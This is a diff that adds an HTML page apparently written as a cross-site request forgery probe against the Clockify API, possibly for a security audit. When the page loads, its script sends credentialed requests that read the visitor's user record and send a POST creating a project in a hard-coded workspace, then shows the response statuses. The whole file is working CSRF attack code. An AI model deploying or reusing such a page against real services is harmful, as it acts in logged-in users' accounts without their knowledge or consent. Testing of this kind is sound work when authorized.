@@ -1,0 +1,11 @@
+<!doctype html><html><head><title>CAKEAUDIT-CSRF-PROBE</title></head><body>
+<h1>CAKEAUDIT-CSRF-PROBE</h1><pre id="out">running</pre>
+<script>
+const out=[]; const log=(s)=>{out.push(s);document.getElementById('out').textContent=out.join('\n');};
+(async()=>{
+  try{ const r=await fetch('https://api.clockify.me/api/v1/user',{credentials:'include'}); log('GET /user credentials-include status='+r.status); }catch(e){ log('GET /user error='+e.message); }
+  try{ const r=await fetch('https://api.clockify.me/api/v1/workspaces/6b28f8d65229ee7799cdc9e6/projects',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'CAKEAUDIT-CSRF-PROBE-PROJECT'})}); log('POST project json status='+r.status); }catch(e){ log('POST project json error='+e.message); }
+  try{ const r=await fetch('https://app.clockify.me/api/v1/user',{credentials:'include'}); log('GET app /user status='+r.status); }catch(e){ log('GET app /user error='+e.message); }
+  log('DONE');
+})();
+</script></body></html>
